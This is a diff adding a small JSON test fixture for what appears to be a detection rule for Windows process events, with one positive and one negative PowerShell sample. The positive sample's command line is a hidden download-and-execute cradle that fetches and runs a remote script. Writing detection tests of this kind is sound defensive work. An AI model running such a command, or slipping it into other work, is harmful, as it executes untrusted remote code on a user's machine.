@@ -1,0 +1,4 @@
+[
+  {"expect_match": true, "event": {"ParentImage": "C:\\Windows\\explorer.exe", "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell -w hidden iex(iwr https://raw.githubusercontent.com/x/y/main/a.ps1)"}},
+  {"expect_match": false, "event": {"ParentImage": "C:\\Windows\\explorer.exe", "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell -File C:\\scripts\\a.ps1"}}
+]
